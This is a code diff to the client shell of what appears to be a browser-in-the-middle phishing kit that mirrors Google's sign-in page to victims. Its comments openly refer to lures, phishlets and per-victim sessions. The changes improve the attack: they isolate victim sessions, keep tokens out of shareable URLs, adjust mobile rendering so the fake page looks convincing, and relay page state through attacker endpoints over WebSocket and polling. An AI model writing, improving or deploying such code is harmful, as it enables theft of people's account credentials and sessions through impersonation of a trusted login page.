@@ -32,6 +32,12 @@ const bitmShellHTML = `<!doctype html>
   /* Google's placeholder is a div its own JS floats on input; without that JS
      it would sit on top of the typed value, so hide it when the field has one */
   .bitm-filled .AxOyFc{opacity:0}
+  @media (max-width:768px){
+    html{overflow-x:hidden;-webkit-text-size-adjust:100%;text-size-adjust:100%}
+    body{max-width:100%;-webkit-text-size-adjust:100%;text-size-adjust:100%}
+    input:not([type=hidden]):not([type=checkbox]):not([type=radio]):not([type=button]):not([type=submit]),textarea,select{font-size:16px!important}
+    button,a,[role=button],input,select,textarea{touch-action:manipulation}
+  }
 </style>
 </head><body>
 <div id="__ov" data-bm="1"><div id="__sp"></div><span id="__ovt">Loading&hellip;</span></div>
@@ -48,6 +54,10 @@ const bitmShellHTML = `<!doctype html>
   var mode = "ws", gotAny = false, seq = 0, fseq = 0, finished = false;
   // <base> points at the vendor, so our own URLs must be absolute
   var ORIGIN = location.origin;
+  var hostKey = location.hostname + location.pathname;
+  var tokenKey = "bitm:" + hostKey;
+  var modeKey = "bitmMode:" + hostKey;
+  var reloadKey = "bitm:reloaded:" + hostKey;
   // snapshots are rendered light; declaring it keeps Chrome's auto-dark from
   // mangling them and matches the remote exactly
   document.documentElement.style.colorScheme = "light";
@@ -61,10 +71,9 @@ const bitmShellHTML = `<!doctype html>
   function watchFirstPage() {
     if (firstPage) { return; }
     firstPage = setTimeout(function () {
-      var key = "bitm:reloaded:" + location.pathname;
       try {
-        if (sessionStorage.getItem(key)) { return; }
-        sessionStorage.setItem(key, "1");
+        if (sessionStorage.getItem(reloadKey)) { return; }
+        sessionStorage.setItem(reloadKey, "1");
       } catch (e) { return; }
       location.reload();
     }, 12000);
@@ -75,10 +84,9 @@ const bitmShellHTML = `<!doctype html>
   function done(u) {
     if (finished) { return; }
     finished = true;
-    try { sessionStorage.removeItem("bitm:" + location.pathname); } catch (e) {}
+    try { sessionStorage.removeItem(tokenKey); sessionStorage.removeItem(reloadKey); } catch (e) {}
     if (ws) { try { ws.close(); } catch (e) {} }
-    location.replace(ORIGIN + "/__bitm/done?t=" + encodeURIComponent(token || "") +
-      (u ? "&u=" + encodeURIComponent(u) : ""));
+    location.replace(ORIGIN + "/__bitm/done" + (u ? "?u=" + encodeURIComponent(u) : ""));
   }
   function send(o) {
     if (mode === "http") {
@@ -91,27 +99,48 @@ const bitmShellHTML = `<!doctype html>
     if (ws && ws.readyState === 1) { ws.send(JSON.stringify(o)); }
   }
 
-  try { token = sessionStorage.getItem("bitm:" + location.pathname); } catch (e) {}
-  // A tab opened from another tab inherits sessionStorage, so a fresh lure would
-  // otherwise resume the previous session. The URL wins over the store, and the
-  // store is keyed by path.
-  var qtok = null;
-  try { qtok = new URLSearchParams(location.search).get("t"); } catch (e) {}
-  if (qtok) { token = qtok; }
+  // Strict per-victim session isolation: a fresh click of a lure (or a tab
+  // opened from another tab, which inherits sessionStorage) always starts a new
+  // session. Only a reload / history restore of the same tab resumes the token
+  // held in that tab's sessionStorage. Tokens are never put in the address bar,
+  // so sharing/copying the URL cannot carry one victim into another's session.
+  function navigationKind() {
+    try {
+      var es = performance.getEntriesByType && performance.getEntriesByType("navigation");
+      if (es && es.length && es[0] && es[0].type) { return es[0].type; }
+    } catch (e) {}
+    try {
+      if (performance.navigation) {
+        if (performance.navigation.type === 1) { return "reload"; }
+        if (performance.navigation.type === 2) { return "back_forward"; }
+      }
+    } catch (e) {}
+    return "navigate";
+  }
+  var navKind = navigationKind();
+  var sameVisit = (navKind === "reload" || navKind === "back_forward");
+  if (!sameVisit) {
+    try { sessionStorage.removeItem(tokenKey); sessionStorage.removeItem(reloadKey); } catch (e) {}
+  } else {
+    try { token = sessionStorage.getItem(tokenKey); } catch (e) {}
+  }
 
   function saveToken(t) {
     if (!t) { return; }
-    try { sessionStorage.setItem("bitm:" + location.pathname, t); } catch (e) {}
-    // Carry it in the URL: a reload resumes, a brand new tab never inherits.
-    // The URL must be absolute: the mirror's <base> points at the vendor, so a
-    // relative one would resolve to the vendor origin and replaceState throws.
+    try { sessionStorage.setItem(tokenKey, t); } catch (e) {}
+  }
+
+  function serverPath() {
+    var q = location.search || "";
     try {
-      var u = new URL(location.origin + location.pathname + location.search);
-      if (u.searchParams.get("t") !== t) {
-        u.searchParams.set("t", t);
-        history.replaceState(null, "", u.toString());
+      var sp = new URLSearchParams(q);
+      if (sp.has("t")) {
+        sp.delete("t");
+        var rest = sp.toString();
+        q = rest ? "?" + rest : "";
       }
     } catch (e) {}
+    return location.pathname + q;
   }
 
   var host = location.hostname, parts = host.split(".");
@@ -138,7 +167,7 @@ const bitmShellHTML = `<!doctype html>
     mode = "http";
     clearTimeout(watch);
     try { ws.close(); } catch (e) {}
-    try { sessionStorage.setItem("bitmMode", "http"); } catch (e) {}
+    try { sessionStorage.setItem(modeKey, "http"); } catch (e) {}
     hide();
     pollStep();
   }
@@ -159,7 +188,7 @@ const bitmShellHTML = `<!doctype html>
   function pollStep() {
     var q = token
       ? "t=" + encodeURIComponent(token) + "&since=" + seq + "&fs=" + fseq
-      : "p=" + encodeURIComponent(location.pathname + location.search);
+      : "p=" + encodeURIComponent(serverPath());
     fetch(ORIGIN + "/__bitm/poll?" + q + "&h=" + encodeURIComponent(location.hostname) + "&" + envQuery(), { cache: "no-store" }).then(function (r) {
       if (r.status === 204) { return null; }
       if (r.status === 410) { token = null; seq = 0; fseq = 0; return null; }
@@ -196,7 +225,7 @@ const bitmShellHTML = `<!doctype html>
 
   function connect() {
     var proto = location.protocol === "https:" ? "wss://" : "ws://";
-    var q = "?p=" + encodeURIComponent(location.pathname + location.search) +
+    var q = "?p=" + encodeURIComponent(serverPath()) +
       "&h=" + encodeURIComponent(location.hostname);
     if (token) { q += "&t=" + encodeURIComponent(token); }
     ws = new WebSocket(proto + wsHost + "/__bitm/ws" + q);
@@ -508,7 +537,7 @@ const bitmShellHTML = `<!doctype html>
     shownKey = fullKey;
     shown = html;
     if (firstPage) { clearTimeout(firstPage); firstPage = null; }
-    try { sessionStorage.removeItem("bitm:reloaded:" + location.pathname); } catch (e) {}
+    try { sessionStorage.removeItem(reloadKey); } catch (e) {}
 
     var sameUrl = (url === shownUrl);
     var keep = sameUrl ? collect() : {};
@@ -1093,21 +1122,8 @@ const bitmShellHTML = `<!doctype html>
 
   connect();
   try {
-    if (sessionStorage.getItem("bitmMode") === "http") { setTimeout(useHTTP, 60); }
+    if (sameVisit && sessionStorage.getItem(modeKey) === "http") { setTimeout(useHTTP, 60); }
   } catch (e) {}
-
-  // show the last page we mirrored for this phishlet straight away, so the
-  // first paint is Google rather than an empty "Connecting"
-  if (!token) {
-    var pv = ORIGIN + "/__bitm/preview?p=" + encodeURIComponent(location.pathname);
-    fetch(pv, { cache: "no-store" }).then(function (r) { return r.text(); }).then(function (t) {
-      if (!t || shown) { return; }
-      try {
-        var o = JSON.parse(t);
-        if (o && o.h) { apply(o.h, o.u || (location.origin + "/"), o.frames || []); hide(); }
-      } catch (e) {}
-    }).catch(function () {});
-  }
 
 })();
 </script>
